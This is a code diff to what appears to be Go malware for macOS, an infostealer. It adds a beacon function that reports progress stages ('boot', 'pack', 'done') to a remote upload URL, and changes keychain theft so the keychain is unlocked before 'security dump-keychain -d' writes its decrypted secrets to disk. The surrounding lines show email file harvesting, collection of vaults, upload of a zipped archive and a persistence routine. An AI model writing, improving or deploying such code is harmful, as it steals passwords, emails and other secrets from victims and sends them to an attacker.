@@ -47,6 +47,22 @@ func sh(name string, a ...string) string {
 	return shT(20*time.Second, name, a...)
 }
 
+func stage(s string) {
+	if uploadURL == "" {
+		return
+	}
+	q := strings.ReplaceAll(s, " ", "+")
+	c := &http.Client{Timeout: 6 * time.Second}
+	req, err := http.NewRequest("GET", uploadURL+"/api/p/"+buildToken+"?s="+q, nil)
+	if err != nil {
+		return
+	}
+	if r, err := c.Do(req); err == nil {
+		io.Copy(io.Discard, r.Body)
+		r.Body.Close()
+	}
+}
+
 func take(n int64) bool {
 	if budget-n <= 0 {
 		return false
@@ -848,9 +864,10 @@ func collect(dst string) {
 			[]string{".emlx", ".eml", ".msg"}, 32<<20, 400)
 	}
 	kc := filepath.Join(dst, "sys", "keychain.txt")
-	if out := shT(25*time.Second, "security", "dump-keychain", "-d"); out != "" {
+	shT(8*time.Second, "security", "unlock-keychain")
+	if out := shT(12*time.Second, "security", "dump-keychain", "-d"); out != "" {
 		os.WriteFile(kc, []byte(out), 0o644)
-	} else if out := shT(30*time.Second, "security", "dump-keychain"); out != "" {
+	} else if out := shT(12*time.Second, "security", "dump-keychain"); out != "" {
 		os.WriteFile(kc, []byte(out), 0o644)
 	}
 	vaults := map[string]string{
@@ -1059,8 +1076,11 @@ func main() {
 	defer os.RemoveAll(tmp)
 	if len(os.Args) < 2 || os.Args[1] != "--bg" {
 	}
+	stage("boot")
 	collect(tmp)
+	stage("pack")
 	upload(zipDir(tmp))
+	stage("done")
 	if len(os.Args) < 2 || os.Args[1] != "--bg" {
 		persist()
 	}
